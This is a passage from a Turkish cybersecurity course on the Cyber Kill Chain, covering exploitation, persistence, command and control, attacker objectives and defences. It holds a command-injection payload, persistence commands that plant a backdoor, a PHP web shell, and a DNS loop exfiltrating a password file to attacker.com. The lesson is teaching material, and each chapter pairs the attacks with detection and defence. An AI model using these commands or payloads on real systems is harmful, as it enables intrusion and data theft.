+<p><code>vulnerable-site.com</code> adresinde, kullanıcıdan bir IP adresi alıp "ping" atan bir araç bulunmaktadır.</p>
+<p><strong>Normal İstek (Payloadsız):</strong>
+Kullanıcı <code>8.8.8.8</code> girer.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Normal İstek</span></div><pre><code class="hljs"><span class="hljs-keyword">POST</span> <span class="hljs-string">/ping.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>vulnerable-site.com
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+ip=8.8.8.8</code></pre></div>
+<p><strong>Arka Plandaki (Zafiyetli) PHP Kodu:</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Zafiyetli Kod</span></div><pre><code class="hljs"><span class="hljs-meta">&lt;?php</span>
+    <span class="hljs-variable">$ip</span> = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'ip'</span>];
+    <span class="hljs-comment">// Girdi filtrelenmeden doğrudan shell komutuna ekleniyor!</span>
+    <span class="hljs-variable">$output</span> = <span class="hljs-title function_ invoke__">shell_exec</span>(<span class="hljs-string">"ping -c 4 "</span> . <span class="hljs-variable">$ip</span>);
+    <span class="hljs-keyword">echo</span> <span class="hljs-variable">$output</span>;
+<span class="hljs-meta">?&gt;</span></code></pre></div>
+<h3 id="baslik-7" tabindex="-1">Sömürü (Payloadlı İstek)</h3>
+<p>Saldırgan, IP adresi yerine, komut ayırıcı karakterler (<code>;</code>, <code>|</code>, <code>&amp;&amp;</code>) kullanarak kendi komutunu ekler.</p>
+<p><strong>Payload:</strong> <code>8.8.8.8; whoami</code></p>
+<p><strong>Zararlı İstek (HTTP İsteği):</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Malicious Request</span></div><pre><code class="hljs"><span class="hljs-keyword">POST</span> <span class="hljs-string">/ping.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>vulnerable-site.com
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+ip=8.8.8.8; whoami</code></pre></div>
+<p><strong>Sömürü Sonrası Cevap (HTTP Yanıtı):</strong>
+Sunucu önce ping komutunu çalıştırır, ardından <code>whoami</code> komutunu çalıştırır ve sonucu döner.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Yanıt</span></div><pre><code class="hljs"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>text/html
+
+PING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
+64 bytes from 8.8.8.8: icmp_seq=1 ttl=118 time=13.2 ms
+...
+--- 8.8.8.8 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss
+
+www-data</code></pre></div>
+<p>En alttaki <code>www-data</code> çıktısı, saldırganın sunucu üzerinde komut çalıştırabildiğini (Sömürü aşamasının başarılı olduğunu) kanıtlar. Bu noktadan sonra saldırgan, <code>wget</code> veya <code>curl</code> komutlarıyla kendi sunucusundan asıl zararlı yazılımı (Reverse Shell vb.) indirip çalıştırabilir.</p>
+<h2 id="baslik-8" tabindex="-1">Bellek Bozulması (Memory Corruption) - Buffer Overflow</h2>
+<p>Uygulama seviyesinde değil de sistem seviyesinde (C/C++ ile yazılmış programlarda) sömürü genellikle bellek yönetimi hatalarından kaynaklanır.</p>
+<p><strong>Mantık:</strong>
+Program, kullanıcıdan gelen veriyi saklamak için bellekte (Stack) belirli bir alan (Buffer) ayırır. Eğer program giren verinin boyutunu kontrol etmezse, saldırgan ayrılan alandan daha büyük bir veri göndererek belleğin diğer kısımlarını (özellikle dönüş adresi - Return Address) üzerine yazar.</p>
+<p>Saldırgan, dönüş adresini kendi zararlı kodunun (Shellcode) bulunduğu bellek adresiyle değiştirirse, CPU normal akış yerine saldırganın kodunu çalıştırır.</p>
+<h2 id="baslik-9" tabindex="-1">Sömürü Aşamasında Savunma</h2>
+<p>Sömürü aşamasını engellemek için sistemlerin "zafiyetsiz" veya "sıkılaştırılmış" (hardened) olması gerekir.</p>
+<ol>
+<li><strong>Yama Yönetimi (Patch Management):</strong> İşletim sistemleri ve uygulamalar düzenli olarak güncellenmelidir. (Örn: EternalBlue zafiyeti için yama yayınlanmıştı).</li>
+<li><strong>Girdi Doğrulama (Input Validation):</strong> Web uygulamalarında kullanıcıdan gelen tüm veriler filtrelenmeli ve temizlenmelidir.</li>
+<li><strong>Exploit Önleme Teknolojileri:</strong>
+<ul>
+<li><strong>DEP (Data Execution Prevention):</strong> Belleğin veri alanlarında kod çalıştırılmasını engeller.</li>
+<li><strong>ASLR (Address Space Layout Randomization):</strong> Bellek adreslerini rastgele dağıtarak saldırganın doğru adresi bulmasını zorlaştırır.</li>
+</ul>
+</li>
+<li><strong>WAF (Web Application Firewall):</strong> SQLi, XSS gibi web tabanlı saldırı imzalarını tanır ve bloklar.</li>
+<li><strong>EDR (Endpoint Detection and Response):</strong> Beklenmedik proses davranışlarını (örneğin Word uygulamasının PowerShell çalıştırması) tespit eder ve durdurur.</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 6 / 10</div><h1>Kurulum (Installation)</h1></header><div class="training-markdown"><p>Sömürü aşaması başarılı olduktan sonra saldırgan hedef sistemde kod çalıştırma yetkisine sahiptir. Ancak bu erişim genellikle geçicidir. Kullanıcı bilgisayarı kapatırsa, uygulamayı sonlandırırsa veya ağ bağlantısı kesilirse saldırganın erişimi kaybolur.</p>
+<p><strong>Kurulum (Installation)</strong> aşaması, saldırganın sistemde <strong>Kalıcılık (Persistence)</strong> sağlamak için arka kapılar (backdoor) yerleştirdiği veya konfigürasyonları değiştirdiği aşamadır. Amaç, sistem yeniden başlatılsa bile erişimi korumaktır.</p>
+<h2 id="baslik-1" tabindex="-1">Yaygın Kalıcılık Yöntemleri (Persistence Mechanisms)</h2>
+<h3 id="baslik-2" tabindex="-1">1. Windows Kayıt Defteri (Registry Keys)</h3>
+<p>Windows işletim sisteminde, sistem açılışında otomatik olarak çalıştırılacak programların listesi Kayıt Defteri'nde (Registry) tutulur. Saldırganlar zararlı yazılımlarını bu anahtarlara eklerler.</p>
+<p><strong>En Sık Kullanılan Anahtarlar:</strong></p>
+<ul>
+<li><code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code></li>
+<li><code>HKLM\Software\Microsoft\Windows\CurrentVersion\Run</code></li>
+<li><code>HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce</code></li>
+</ul>
+<p><strong>Örnek Saldırgan Komutu (Terminal):</strong>
+Saldırgan, zararlı <code>backdoor.exe</code> dosyasını başlangıca eklemek için komut satırını kullanabilir:</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Persistence via Registry</span></div><pre><code>reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v <span class="tok-str">"WindowsUpdater"</span> /t REG_SZ /d <span class="tok-str">"C:\Users\Public\backdoor.exe"</span> /f</code></pre></div>
+<p>Bu komut, <code>backdoor.exe</code> dosyasının her kullanıcı oturum açtığında "WindowsUpdater" adıyla çalışmasını sağlar.</p>
+<h3 id="baslik-3" tabindex="-1">2. Zamanlanmış Görevler (Scheduled Tasks / Cron Jobs)</h3>
+<p>Saldırganlar, zararlı yazılımlarını belirli zaman aralıklarında veya belirli olaylarda (bilgisayar açıldığında, kilitlendiğinde) çalışacak şekilde zamanlayabilirler.</p>
+<p><strong>Windows (Schtasks):</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Creating Scheduled Task</span></div><pre><code>schtasks /create /sc onlogon /tn <span class="tok-str">"SecurityHealthCheck"</span> /tr <span class="tok-str">"C:\Users\Public\backdoor.exe"</span></code></pre></div>
+<p><strong>Linux (Cron Job):</strong>
+Saldırgan <code>/etc/crontab</code> dosyasına veya kullanıcının crontab dosyasına bir satır ekleyebilir.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Crontab Persistence</span></div><pre><code><span class="tok-prompt"># </span>Her saat başı reverse shell scriptini çalıştır
+<span class="tok-num">0</span> * * * * /bin/bash /var/tmp/rev_shell.sh</code></pre></div>
+<h3 id="baslik-4" tabindex="-1">3. Servis Oluşturma</h3>
+<p>Saldırganlar, zararlı yazılımlarını bir Windows servisi veya Linux daemon'u olarak kaydedebilirler. Servisler genellikle SYSTEM (veya root) yetkisiyle çalışır, bu da saldırgana yüksek yetkili kalıcı erişim sağlar.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Service Creation via SC</span></div><pre><code>sc create <span class="tok-str">"MaliciousService"</span> binPath= <span class="tok-str">"C:\Users\Public\backdoor.exe"</span> start= auto
+sc start <span class="tok-str">"MaliciousService"</span></code></pre></div>
+<h3 id="baslik-5" tabindex="-1">4. Web Shell (Web Sunucuları İçin)</h3>
+<p>Eğer hedef bir web sunucusuysa, saldırgan erişilebilir bir dizine küçük bir script dosyası (Web Shell) bırakır. Bu dosya üzerinden her zaman sisteme komut gönderebilir.</p>
+<p><strong>Örnek PHP Web Shell (<code>config_update.php</code>):</strong></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">PHP Web Shell</span></div><pre><code class="hljs"><span class="hljs-meta">&lt;?php</span>
+    <span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_REQUEST</span>[<span class="hljs-string">'cmd'</span>])){
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"&lt;pre&gt;"</span> . <span class="hljs-title function_ invoke__">shell_exec</span>(<span class="hljs-variable">$_REQUEST</span>[<span class="hljs-string">'cmd'</span>]) . <span class="hljs-string">"&lt;/pre&gt;"</span>;
+    }
+<span class="hljs-meta">?&gt;</span></code></pre></div>
+<p>Saldırgan tarayıcıdan <code>http://target-site.com/config_update.php?cmd=cat+/etc/passwd</code> adresine giderek erişimini sürdürür.</p>
+<h3 id="baslik-6" tabindex="-1">5. Başlangıç Klasörü</h3>
+<p>Windows'ta <code>C:\Users\&lt;User&gt;\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup</code> klasörüne atılan dosyalar, kullanıcı oturum açtığında otomatik çalışır.</p>
+<h3 id="baslik-7" tabindex="-1">6. DLL Hijacking (DLL Arama Sırasını Suistimal Etme)</h3>
+<p>Uygulamalar çalışırken ihtiyaç duydukları DLL dosyalarını belirli bir sıraya göre ararlar. Saldırgan, uygulamanın aradığı bir DLL isminde zararlı bir DLL dosyasını uygulamanın çalıştığı dizine koyarsa, uygulama gerçek DLL yerine zararlı DLL'i yükler ve çalıştırır.</p>
+<h2 id="baslik-8" tabindex="-1">Kurulum Aşaması Analizi: Dropper vs Downloader</h2>
+<p>Sömürü sonrası kurulum yapılırken genellikle iki tür araç kullanılır:</p>
+<ol>
+<li><strong>Dropper:</strong> Zararlı yazılımı kendi içinde barındırır. Çalıştığında asıl zararlıyı diske "bırakır" (drop) ve çalıştırır. Dosya boyutu daha büyüktür.</li>
+<li><strong>Downloader:</strong> Çok küçüktür. Sadece internete bağlanıp asıl büyük zararlı yazılımı indirir ve çalıştırır.</li>
+</ol>
+<h2 id="baslik-9" tabindex="-1">Kurulum Aşamasında Tespit ve Savunma</h2>
+<p>Kurulum aşaması, saldırganın sistemde "dosya değişikliği" veya "konfigürasyon değişikliği" yaptığı aşamadır. Bu değişiklikler iz bırakır.</p>
+<ol>
+<li><strong>FIM (File Integrity Monitoring):</strong> Kritik sistem dosyalarındaki ve konfigürasyonlardaki değişiklikleri izleyen yazılımlar (örneğin Wazuh, Tripwire). Web dizinlerine yeni bir <code>.php</code> veya <code>.aspx</code> dosyası eklendiğinde alarm vermelidir.</li>
+<li><strong>Kayıt Defteri İzleme:</strong> <code>Run</code> ve <code>RunOnce</code> anahtarlarına yapılan eklemeler izlenmelidir.</li>
+<li><strong>Yetki Yönetimi (Least Privilege):</strong> Kullanıcıların yönetici (admin) yetkilerine sahip olmaması, saldırganın Registry'ye yazmasını veya Servis oluşturmasını engeller.</li>
+<li><strong>Uygulama İzin Listesi (AppLocker / Whitelisting):</strong> Sadece onaylı yazılımların ve scriptlerin çalışmasına izin vermek, saldırganın <code>backdoor.exe</code> dosyasını diske kaydetse bile çalıştıramamasını sağlar.</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 7 / 10</div><h1>Komuta ve Kontrol (C2)</h1></header><div class="training-markdown"><p><strong>Komuta ve Kontrol (C2)</strong> aşaması, saldırganın hedef sistemle iletişim kurduğu ve onu uzaktan yönettiği aşamadır. Önceki aşamalarda (Sömürü, Kurulum) sistem ele geçirilmiş olsa da, saldırganın sistemden veri çekmesi, yeni komutlar göndermesi veya başka hedeflere sıçraması için bir iletişim kanalına ihtiyacı vardır.</p>
+<p>Bu kanal, saldırının "elleri ve kollarıdır". C2 bağlantısı kesilirse, saldırganın sistem üzerindeki kontrolü kaybolur (eğer otonom bir malware değilse).</p>
+<h2 id="baslik-1" tabindex="-1">C2 Mimarisi ve İletişim Yöntemleri</h2>
+<p>Saldırganlar, C2 trafiğinin normal ağ trafiği içinde kaybolmasını ve güvenlik cihazları tarafından fark edilmemesini isterler. Bu nedenle genellikle kurumsal ağlarda izin verilen protokolleri kullanırlar.</p>
+<h3 id="baslik-2" tabindex="-1">1. HTTP / HTTPS (Web Trafiği)</h3>
+<p>En yaygın yöntemdir. Zararlı yazılım, saldırganın sunucusuna (C2 Server) düzenli olarak HTTP istekleri gönderir. Bu istekler, bir kullanıcının web'de gezinmesi gibi görünür.</p>
+<p><strong>Örnek C2 Trafiği (Beaconing):</strong>
+Zararlı yazılım her 60 saniyede bir saldırganın sunucusuna "Yapılacak iş var mı?" diye sorar.</p>
+<p><em>İstek (Bot -&gt; C2):</em></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">C2 İsteği</span></div><pre><code class="hljs"><span class="hljs-keyword">GET</span> <span class="hljs-string">/search?q=news&amp;id=a1b2c3d4</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>cdn-news-updates.com
+<span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Windows NT 10.0; Win64; x64)</code></pre></div>
+<p>Burada <code>id=a1b2c3d4</code>, ele geçirilen makinenin kimliğidir. Domain (<code>cdn-news-updates.com</code>) saldırganın kontrolündedir ancak masum görünmektedir.</p>
+<p><em>Cevap (C2 -&gt; Bot):</em>
+Saldırgan komut göndermek istiyorsa (örneğin <code>whoami</code>), bu komutu şifreli veya encode edilmiş olarak cevapta gönderir.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">C2 Yanıtı</span></div><pre><code class="hljs"><span class="hljs-meta">HTTP/1.1</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>text/html
+<span class="hljs-attribute">Set-Cookie</span><span class="hljs-punctuation">: </span>session=Base64EncodedCommand...
+
+&lt;html&gt;...&lt;/html&gt;</code></pre></div>
+<h3 id="baslik-3" tabindex="-1">2. DNS Tunneling</h3>
+<p>Kurumlar genellikle web trafiğini filtreler ancak DNS sorgularına daha az kısıtlama getirir. Saldırganlar, veriyi DNS sorgularının içine gizleyerek dışarı çıkarırlar.</p>
+<p><em>Mantık:</em>
+Zararlı yazılım, dışarı çıkarmak istediği veriyi (örneğin "password123") bir alt alan adı (subdomain) gibi kodlar ve sorgular.
+<code>Sorgu: password123.attacker.com</code></p>
+<p>DNS sunucusu bu sorguyu çözemez ve <code>attacker.com</code>'un yetkili isim sunucusuna (bu sunucu saldırgandır) iletir. Saldırgan bu sorguyu gördüğünde veriyi almış olur.</p>
+<h3 id="baslik-4" tabindex="-1">3. Diğer Protokoller</h3>
+<ul>
+<li><strong>ICMP:</strong> Ping paketlerinin içine veri gizleme.</li>
+<li><strong>FTP / SMTP:</strong> Dosya transfer veya mail protokollerini kullanma.</li>
+<li><strong>Sosyal Medya / Bulut Servisleri:</strong> Saldırganlar C2 komutlarını Twitter gönderilerine, Google Drive dosyalarına veya Telegram mesajlarına gizleyebilirler. Malware bu meşru servisleri kontrol eder ve komutları okur. Bu trafiği engellemek zordur çünkü meşru sitelere gitmektedir.</li>
+</ul>
+<h2 id="baslik-5" tabindex="-1">Beaconing ve Jitter</h2>
+<p>Zararlı yazılımların C2 sunucusuna belirli aralıklarla bağlanmasına <strong>Beaconing</strong> (İşaret fişeği) denir.</p>
+<ul>
+<li><strong>Düzenli Beacon:</strong> Her 60 saniyede bir tam zamanında bağlantı kurar. Bu, SIEM sistemleri tarafından matematiksel analizle kolayca tespit edilebilir.</li>
+<li><strong>Jitter (Sapma):</strong> Tespit edilmeyi zorlaştırmak için saldırganlar "Jitter" ekler. Örneğin %20 Jitter ile 60 saniyelik bir beacon, 48 ile 72 saniye arasında rastgele bir zamanda bağlanır.</li>
+</ul>
+<h2 id="baslik-6" tabindex="-1">Domain Generation Algorithms (DGA)</h2>
+<p>C2 sunucuları IP tabanlı engellemelere veya domain kapatmalarına (takedown) karşı savunmasızdır. Bunu aşmak için malware, <strong>DGA</strong> kullanır.
+Malware ve saldırgan, aynı matematiksel algoritmayı kullanarak her gün binlerce rastgele domain üretir (örn: <code>xhz123askla.com</code>, <code>qwe987poiu.com</code>). Saldırgan bunlardan sadece birini satın alır ve aktif eder. Malware sırayla hepsini dener, aktif olana bağlandığında C2 kanalı kurulmuş olur. Savunmacıların tüm olası domainleri engellemesi imkansızdır.</p>
+<h2 id="baslik-7" tabindex="-1">C2 Aşamasında Tespit ve Savunma</h2>
+<p>C2, ağ trafiği analizinin en kritik olduğu yerdir.</p>
+<ol>
+<li>
+<p><strong>Proxy ve Firewall Log Analizi:</strong></p>
+<ul>
+<li>Bilinmeyen veya yeni kaydedilmiş domainlere giden trafik.</li>
+<li>Mesai saatleri dışında (gece 3<span></span>) oluşan düzenli trafik.</li>
+<li>Uzun bağlantı süreleri (Long duration connections).</li>
+<li>User-Agent anormallikleri (Örn: PowerShell User-Agent'ı ile web'e çıkış).</li>
+</ul>
+</li>
+<li>
+<p><strong>DNS Analizi:</strong></p>
+<ul>
+<li>Aşırı uzun subdomain sorguları (DNS Tunneling belirtisi).</li>
+<li>NXDOMAIN (Bulunamadı) cevaplarının yüksek sayısı (DGA belirtisi).</li>
+</ul>
+</li>
+<li>
+<p><strong>Tehdit İstihbaratı (Threat Intelligence):</strong></p>
+<ul>
+<li>Bilinen C2 IP adreslerinin ve domainlerinin (IOC) güvenlik cihazlarına (SIEM, Firewall) entegre edilmesi ve engellenmesi.</li>
+</ul>
+</li>
+<li>
+<p><strong>Ağ Segmentasyonu:</strong></p>
+<ul>
+<li>Kritik sunucuların internete doğrudan erişiminin kesilmesi. C2 kanalının kurulmasını fiziksel olarak engeller.</li>
+</ul>
+</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 8 / 10</div><h1>Hedef Üzerindeki Eylemler (Actions on Objectives)</h1></header><div class="training-markdown"><p>Cyber Kill Chain'in son aşaması olan <strong>Hedef Üzerindeki Eylemler (Actions on Objectives)</strong>, saldırganın tüm çabalarının sonucuna ulaştığı noktadır. Saldırgan artık ağın içindedir, kalıcılığı sağlamıştır, komuta merkezine bağlıdır ve asıl amacını gerçekleştirmeye hazırdır.</p>
+<p>Saldırının amacı politik, finansal veya askeri olabilir. Bu amaç, bu aşamada yapılan eylemleri belirler.</p>
+<h2 id="baslik-1" tabindex="-1">Olası Eylemler ve Hedefler</h2>
+<h3 id="baslik-2" tabindex="-1">1. Veri Hırsızlığı (Data Exfiltration)</h3>
+<p>En yaygın hedeftir. Hassas verilerin (müşteri bilgileri, kredi kartları, kaynak kodlar, devlet sırları) kurum dışına çıkarılmasıdır.</p>
+<p><strong>Yöntemler:</strong></p>
+<ul>
+<li>Veriyi şifreleyip (RAR/ZIP) parçalara bölerek dışarı taşıma.</li>
+<li>DNS Tunneling, ICMP veya HTTPS üzerinden veri kaçırma.</li>
+<li>Bulut depolama servislerine (Dropbox, Google Drive) yükleme.</li>
+</ul>
+<h3 id="baslik-3" tabindex="-1">2. Şifreleme ve Fidye (Ransomware)</h3>
+<p>Saldırgan verileri çalmak yerine (veya çaldıktan sonra) tüm sistemleri şifreler ve şifreyi çözmek için fidye (Bitcoin vb.) talep eder.</p>
+<ul>
+<li><strong>Double Extortion (Çifte Şantaj):</strong> Hem verileri şifrelemek hem de "Fidyeyi ödemezseniz verileri halka açıklarız" diye tehdit etmek.</li>
+</ul>
+<h3 id="baslik-4" tabindex="-1">3. Veri Tahribatı ve Sabotaj (Destruction)</h3>
+<p>Amaç kuruma zarar vermekse, saldırganlar verileri silebilir (Wiper malware) veya sistemleri kullanılamaz hale getirebilir (SCADA sistemlerine saldırı, diskleri formatlama).</p>
+<h3 id="baslik-5" tabindex="-1">4. Kaynak Sömürüsü (Resource Hijacking)</h3>
+<p>Sistemin işlemci gücünü kullanarak kripto para madenciliği (Cryptomining) yapmak veya sistemi bir Botnet'in parçası haline getirerek başka hedeflere DDoS saldırısı düzenlemek.</p>
+<h3 id="baslik-6" tabindex="-1">5. Veri Manipülasyonu (Data Manipulation)</h3>
+<p>Verilerin bütünlüğünü bozmak. Örneğin bir banka hesabındaki bakiyeyi değiştirmek veya bir hastanedeki hasta kan grubunu değiştirmek. Bu, fark edilmesi en zor ve potansiyel olarak en tehlikeli saldırı türüdür.</p>
+<h2 id="baslik-7" tabindex="-1">Lateral Movement (Yanal Hareket)</h2>
+<p>Genellikle saldırganın ilk ele geçirdiği makine (Patient Zero), asıl hedefin (örneğin Veritabanı Sunucusu) bulunduğu makine değildir. Bu nedenle saldırgan ağ içinde diğer makinelere sıçramak zorundadır. Bu sürece <strong>Lateral Movement</strong> denir.</p>
+<p><strong>Kullanılan Teknikler:</strong></p>
+<ul>
+<li><strong>Pass the Hash:</strong> Kullanıcının parolasını bilmeden, bellekteki parola özetiyle (NTLM Hash) kimlik doğrulama yapmak.</li>
+<li><strong>RDP / SSH:</strong> Ele geçirilen parolalarla diğer sunuculara uzaktan bağlanmak.</li>
+<li><strong>WMI / PowerShell Remoting:</strong> Windows yönetim araçlarını kullanarak diğer makinelerde komut çalıştırmak.</li>
+</ul>
+<h2 id="baslik-8" tabindex="-1">Eylem Analizi: Veri Kaçırma Örneği</h2>
+<p>Saldırgan hassas verileri <code>passwords.txt</code> dosyasında topladı. Bunu DNS üzerinden kaçırmak istiyor.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="lesson-code-title">Data Exfiltration via DNS</span></div><pre><code><span class="tok-prompt"># </span>Veriyi Hex formatına çevir ve her satırı bir DNS sorgusu olarak gönder
+for line in $(cat passwords.txt | xxd -p); do nslookup $line.attacker.com; done</code></pre></div>
+<p>Bu komut, dosyadaki veriyi parçalar halinde <code>attacker.com</code> sunucusuna DNS sorgusu olarak gönderir. Saldırgan kendi DNS sunucusunda bu logları birleştirerek dosyayı tekrar oluşturur.</p>
+<h2 id="baslik-9" tabindex="-1">Tespit ve Savunma</h2>
+<p>Saldırgan bu aşamaya geldiyse, "savunma hattı kırılmış" demektir. Ancak zarar hala minimize edilebilir.</p>
+<ol>
+<li><strong>DLP (Data Loss Prevention):</strong> Hassas verilerin (TC Kimlik No, Kredi Kartı) ağ dışına çıkışını izleyen ve engelleyen sistemler.</li>
+<li><strong>Anomali Tespiti (UEBA):</strong>
+<ul>
+<li>Bir kullanıcının normalde erişmediği dosyalara erişmesi.</li>
+<li>Gece yarısı yüksek miktarda veri transferi (Upload).</li>
+<li>Kısa sürede çok sayıda dosyanın isminin değişmesi (Ransomware belirtisi).</li>
+</ul>
+</li>
+<li><strong>Ağ Segmentasyonu:</strong> Sunucular arasındaki gereksiz erişimleri kısıtlayarak Yanal Hareketi (Lateral Movement) zorlaştırmak.</li>
+<li><strong>Yedekleme (Backup):</strong> Ransomware saldırılarına karşı en etkili savunma, çevrimdışı (offline) ve güncel yedeklere sahip olmaktır.</li>
+</ol></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 9 / 10</div><h1>Savunma ve Tespit Mekanizmaları</h1></header><div class="training-markdown"><p>Cyber Kill Chain modelinin en büyük gücü, savunmacılara her aşamada saldırıyı durdurma veya tespit etme fırsatı sunmasıdır. Bu bölümde, saldırı zincirinin her halkasına karşı uygulanabilecek savunma stratejilerini ve tespit yöntemlerini inceleyeceğiz.</p>
+<h2 id="baslik-1" tabindex="-1">Savunma Matrisi</h2>
+<p>Savunma eylemleri temel olarak 6 kategoriye (6D) ayrılır:</p>
+<ol>
+<li><strong>Detect (Tespit Et):</strong> Saldırganın varlığını görmek.</li>
+<li><strong>Deny (Engelle):</strong> Saldırının gerçekleşmesini önlemek.</li>
+<li><strong>Disrupt (Boz):</strong> Saldırı akışını kesmek veya durdurmak.</li>
+<li><strong>Degrade (Zayıflat):</strong> Saldırının etkisini veya hızını azaltmak.</li>
+<li><strong>Deceive (Aldat):</strong> Saldırganı yanlış yönlendirmek (Honeypot).</li>
+<li><strong>Destroy (Yok Et):</strong> (Siber dünyada genellikle karşı saldırı anlamına gelir ve yasal olarak sınırlıdır, bu nedenle "Contain/İzole Et" olarak da düşünülebilir).</li>
+</ol>
+<h2 id="baslik-2" tabindex="-1">Aşamaya Göre Savunma Stratejileri</h2>
+<h3 id="baslik-3" tabindex="-1">1. Keşif (Reconnaissance)</h3>
+<ul>
+<li><strong>Tespit:</strong> Web log analizi (tarayıcı User-Agent'ları), Nmap tarama imzaları.</li>
+<li><strong>Engelle:</strong> Firewall kuralları, gereksiz servislerin kapatılması.</li>
+<li><strong>Aldat:</strong> Sahte banner bilgileri göstermek.</li>
+</ul>
+<h3 id="baslik-4" tabindex="-1">2. Silahlanma (Weaponization)</h3>
+<ul>
+<li><strong>Tespit:</strong> N/A (Saldırganın tarafında olur).</li>
+<li><strong>Analiz:</strong> Malware analizi yaparak kullanılan araçları anlamak ve IoC üretmek.</li>
+</ul>
+<h3 id="baslik-5" tabindex="-1">3. İletim (Delivery)</h3>
+<ul>
+<li><strong>Tespit:</strong> Email Gateway analizleri, kullanıcı ihbarları.</li>
+<li><strong>Engelle:</strong> SPF/DKIM/DMARC, zararlı eklerin engellenmesi, URL filtreleme.</li>
+<li><strong>Eğitim:</strong> Kullanıcı farkındalık eğitimleri.</li>
+</ul>
+<h3 id="baslik-6" tabindex="-1">4. Sömürü (Exploitation)</h3>
+<ul>
+<li><strong>Tespit:</strong> EDR (Endpoint Detection Response) alarmları, WAF logları.</li>
+<li><strong>Engelle:</strong> Yama yönetimi (Patching), ASLR/DEP, Güvenli kodlama (Input validation).</li>
+<li><strong>Zayıflat:</strong> Eski işletim sistemlerinin ağdan izole edilmesi.</li>
+</ul>
+<h3 id="baslik-7" tabindex="-1">5. Kurulum (Installation)</h3>
+<ul>
+<li><strong>Tespit:</strong> FIM (Dosya Bütünlük İzleme), Registry değişiklik alarmları.</li>
+<li><strong>Engelle:</strong> Yetki kısıtlaması (Least Privilege), AppLocker (Sadece izinli uygulamalar çalışsın).</li>
+<li><strong>Boz:</strong> Zararlı proseslerin kill edilmesi.</li>
+</ul>
+<h3 id="baslik-8" tabindex="-1">6. Komuta ve Kontrol (C2)</h3>
+<ul>
+<li><strong>Tespit:</strong> DNS trafiği analizi (Uzun domainler), Proxy loglarında şüpheli IP'ler, Beaconing analizi.</li>
+<li><strong>Engelle:</strong> DNS Sinkhole (Zararlı domainleri boşa düşürme), Egress (Giden trafik) filtreleme.</li>
+<li><strong>Aldat:</strong> Saldırganın C2 trafiğini bir Honeypot'a yönlendirmek.</li>
+</ul>
+<h3 id="baslik-9" tabindex="-1">7. Hedef Üzerindeki Eylemler (Actions)</h3>
+<ul>
+<li><strong>Tespit:</strong> DLP (Veri Sızıntısı Önleme) alarmları, UEBA (Kullanıcı Davranış Analizi).</li>
+<li><strong>Engelle:</strong> Veri şifreleme (Data at Rest Encryption), Ağ segmentasyonu.</li>
+<li><strong>Müdahale:</strong> Etkilenen sistemlerin ağdan koparılması (Isolation).</li>
+</ul>
+<h2 id="baslik-10" tabindex="-1">Tespit İçin Kritik Veri Kaynakları</h2>
+<p>Bir SOC (Güvenlik Operasyon Merkezi) analistinin Kill Chain tabanlı tespit yapabilmesi için aşağıdaki log kaynaklarına ihtiyacı vardır:</p>
